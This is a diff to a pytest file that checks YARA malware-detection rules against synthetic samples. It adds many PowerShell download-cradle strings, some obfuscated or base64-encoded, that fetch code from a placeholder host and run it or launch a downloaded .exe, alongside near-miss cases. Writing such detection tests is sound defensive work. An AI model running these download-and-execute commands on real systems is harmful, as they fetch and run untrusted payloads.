@@ -1,7 +1,7 @@
 """33.4: a test for each public YARA rule that no test named. For each rule,
 an inert synthetic input that has every part of its condition matches, and a
-near miss without one part does not. The rules are unchanged; these pin their
-current thresholds (benign-corpus questions are owner items M29, M32, S-Y1-4).
+near miss without one part does not. These pin the current thresholds
+(benign-corpus questions are owner items M29, M32, S-Y1-4).
 Domains are reserved (.invalid); nothing here runs."""
 
 from pathlib import Path
@@ -43,8 +43,8 @@ CASES = {
         f"Files encrypted. Install Tor Browser, open {ONION}, quote your ID to decrypt.".encode(),
         f"Files encrypted. Open {ONION}, quote your ID to decrypt.".encode()),  # no Tor mention
     "LNK_Shortcut_Runs_Script_Host": (
-        LNK_HEADER + "powershell -w hidden".encode("utf-16le"),
-        b"\x00" * 76 + "powershell -w hidden".encode("utf-16le")),        # no shell link header
+        LNK_HEADER + "powershell -w hidden iex $a".encode("utf-16le"),
+        LNK_HEADER + "powershell -w hidden -File a.ps1".encode("utf-16le")),   # CR-54: an administrator's
     "HTA_Application_With_Script_Execution": (
         b'<hta:application id="a"/><script>new ActiveXObject("WScript.Shell").Run("x")</script>',
         b'<html><script>new ActiveXObject("WScript.Shell").Run("x")</script></html>'),
@@ -68,7 +68,7 @@ CASES = {
     "PowerShell_Download_Cradle": (
         b"powershell -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString("
         b"'http://example.invalid/a')\"",
-        b"powershell Get-Help Invoke-WebRequest -Examples"),
+        b"powershell (New-Object Net.WebClient).DownloadFile('http://example.invalid/a.jpg', 'a.jpg')"),
 }
 
 
@@ -91,6 +91,42 @@ def test_the_rule_fires_on_every_part_of_its_condition(engine, tmp_path, rule):
 @pytest.mark.parametrize("rule", sorted(CASES))
 def test_a_near_miss_does_not_fire(engine, tmp_path, rule):
     assert rule not in _rules(engine, tmp_path, CASES[rule][1])
+
+
+URL = "'http://example.invalid/a'"
+
+
+@pytest.mark.parametrize("text", [
+    f"powershell IEX (New-Object Net.WebClient).DownloadString({URL})",
+    f"powershell -c \"(New-Object Net.WebClient).DownloadString({URL}) | iex\"",
+    f"powershell iex(Invoke-WebRequest {URL}).Content",
+    f"#powershell\r\n$c = (New-Object Net.WebClient).DownloadString({URL})\r\niex $c",
+    "powershell iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('eA==')))",
+    f"powershell -WindowStyle Hidden -c Invoke-WebRequest {URL} -OutFile a.jpg",
+    f"powershell -nop -w hidden -c (New-Object Net.WebClient).DownloadFile({URL}, 'a.jpg')",
+    f"powershell -c \"(New-Object Net.WebClient).DownloadFile({URL},'%TEMP%\\a.exe');Start-Process '%TEMP%\\a.exe'\"",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},'a.exe');start a.exe",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},$p); & $p",
+    f"cmd /c powershell \"(New-Object Net.WebClient).DownloadFile({URL}, '%TEMP%\\a.exe')\" & %TEMP%\\a.exe",
+    f"s = \"powershell (New-Object Net.WebClient).DownloadFile({URL},'a.exe')\" & _\r\n  \";Invoke-Item a.exe\"",
+])
+@pytest.mark.parametrize("encoding", ["ascii", "utf-16-le"])
+def test_a_cradle_runs_what_it_downloads(engine, tmp_path, text, encoding):
+    assert "PowerShell_Download_Cradle" in _rules(engine, tmp_path, text.encode(encoding))
+
+
+@pytest.mark.parametrize("text", [
+    # CR-52: "powershell" and a download somewhere in a file run nothing
+    f"# PowerShell: a QR code as a picture\n$w = New-Object Net.WebClient\n$w.DownloadFile({URL}, 'a.jpg')\n'done'",
+    f"powershell $list = [xml](New-Object Net.WebClient).DownloadString({URL}); $list.root.Call",
+    "PowerShell module\nMock Invoke-WebRequest { }\n$bytes = [Convert]::FromBase64String($hash)",
+    "powershell " + "Get-Item iex " + "x " * 300 + f"DownloadString({URL})",        # too far away
+    f"powershell Invoke-WebRequest {URL} -OutFile a.jpg; pixiexplorer; Restart-Process",
+    # how ordinary software says it is installed; the script and web layers look at it
+    f"To install it: powershell -c \"irm {URL} | iex\"",
+])
+def test_a_download_alone_is_no_cradle(engine, tmp_path, text):
+    assert "PowerShell_Download_Cradle" not in _rules(engine, tmp_path, text.encode())
 
 
 def test_every_public_rule_has_a_test():
